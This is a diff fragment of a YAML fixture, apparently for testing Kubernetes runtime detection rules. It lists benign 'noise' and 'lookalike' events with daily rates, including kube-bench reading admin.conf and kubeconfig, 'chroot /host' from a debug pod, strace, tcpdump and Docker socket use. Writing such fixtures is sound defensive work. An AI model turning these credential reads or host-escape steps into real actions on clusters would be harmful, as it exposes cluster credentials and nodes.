+      container.image.repository: docker.io/bitnami/kubectl
+  - name: Python service calls an internal HTTPS service
+    kind: noise
+    per_day: 500
+    fields:
+      evt.type: connect
+      evt.dir: '<'
+      fd.sip: 10.0.12.7
+      fd.sport: 443
+      fd.l4proto: tcp
+      proc.name: python3
+      container.image.repository: registry.example/shop/recommender
+  - name: payment service calls a public API
+    kind: noise
+    per_day: 800
+    fields:
+      evt.type: connect
+      evt.dir: '<'
+      fd.sip: 203.0.113.80
+      fd.sport: 443
+      fd.l4proto: tcp
+      proc.name: python3
+      container.image.repository: registry.example/shop/payments
+  - name: uptime checker curls a public status page
+    kind: noise
+    per_day: 288
+    fields:
+      evt.type: connect
+      evt.dir: '<'
+      fd.sip: 198.51.100.200
+      fd.sport: 443
+      fd.l4proto: tcp
+      proc.name: curl
+      container.image.repository: registry.example/ops/uptime
+  - name: engineer curls a public endpoint from a debug pod
+    kind: lookalike
+    per_day: 4
+    fields:
+      evt.type: connect
+      evt.dir: '<'
+      fd.sip: 198.51.100.33
+      fd.sport: 443
+      fd.l4proto: tcp
+      proc.name: curl
+      container.image.repository: nicolaka/netshoot
+  - name: metrics scrapers reach the kubelet
+    kind: noise
+    per_day: 2880
+    fields:
+      evt.type: connect
+      evt.dir: '<'
+      fd.sip: [10.0.3.21, 10.0.3.22, 10.0.3.23]
+      fd.sport: 10250
+      fd.l4proto: tcp
+      proc.name: [metrics-server, prometheus]
+      container.image.repository: [registry.k8s.io/metrics-server/metrics-server, quay.io/prometheus/prometheus]
+  - name: node-exporter reads host metrics files
+    kind: noise
+    per_day: 8640
+    fields:
+      evt.type: openat
+      evt.is_open_read: true
+      fd.name: [/host/proc/stat, /host/proc/meminfo, /host/sys/class/net/eth0/statistics/rx_bytes, /host/proc/1/mountinfo]
+      proc.name: node_exporter
+      container.image.repository: quay.io/prometheus/node-exporter
+  - name: CIS benchmark job reads control-plane configuration
+    kind: lookalike
+    per_day: 2
+    fields:
+      evt.type: openat
+      evt.is_open_read: true
+      fd.name: [/host/etc/kubernetes/admin.conf, /host/var/lib/kubelet/kubeconfig]
+      proc.name: kube-bench
+      container.image.repository: docker.io/aquasec/kube-bench
+  - name: SRE opens a node debug shell
+    kind: lookalike
+    per_day: 1
+    fields:
+      evt.type: execve
+      proc.name: chroot
+      proc.cmdline: chroot /host
+      proc.pname: sh
+      container.image.repository: docker.io/library/busybox
+  - name: strace in a debug container
+    kind: lookalike
+    per_day: 1
+    fields:
+      evt.type: ptrace
+      evt.dir: '>'
+      evt.arg.request: PTRACE_SEIZE
+      proc.name: strace
+      container.image.repository: nicolaka/netshoot
+  - name: tcpdump in a debug container
+    kind: lookalike
+    per_day: 1
+    fields:
+      evt.type: execve
+      proc.name: tcpdump
+      proc.cmdline: tcpdump -i eth0 -c 100 port 53
+      container.image.repository: nicolaka/netshoot
+  - name: MetalLB speaker answers ARP
+    kind: noise
+    per_day: 24
+    fields:
+      evt.type: socket
+      evt.arg.domain: AF_PACKET
+      proc.name: speaker
+      container.image.repository: quay.io/metallb/speaker
+  - name: monitoring agents read the runtime socket
+    kind: noise
+    per_day: 2880
+    fields:
+      evt.type: connect
+      evt.dir: '<'
+      fd.name: [/host/run/containerd/containerd.sock, /var/run/containerd/containerd.sock]
+      proc.name: [agent, cadvisor]
+      container.image.repository: [gcr.io/datadoghq/agent, gcr.io/cadvisor/cadvisor]
+  - name: CI docker-in-docker build uses the host socket
+    kind: lookalike
+    per_day: 10
+    fields:
+      evt.type: connect
+      evt.dir: '<'
+      fd.name: /var/run/docker.sock
+      proc.name: docker
+      container.image.repository: docker.io/library/docker
+  - name: readiness script waits for a database port
+    kind: noise
+    per_day: 2880
+    fields:
+      evt.type: execve
+      proc.name: nc
+      proc.cmdline: nc -z db.shop.svc 5432
+      proc.pname: sh
+      container.image.repository: registry.example/shop/orders
+  - name: notebook clients reach an internal Jupyter server
+    kind: noise
+    per_day: 200
+    fields:
+      evt.type: connect
+      evt.dir: '<'
+      fd.sip: 10.0.5.5
+      fd.sport: 9999
+      fd.l4proto: tcp
+      proc.name: python3
+      container.image.repository: registry.example/data/notebook
+  - name: node configuration DaemonSet updates a systemd drop-in
+    kind: lookalike
+    per_day: 1
+    fields:
+      evt.type: openat
+      evt.is_open_write: true
+      fd.name: /host/etc/systemd/system/kubelet.service.d/20-node.conf
+      proc.name: node-config
+      container.image.repository: registry.example/platform/node-config
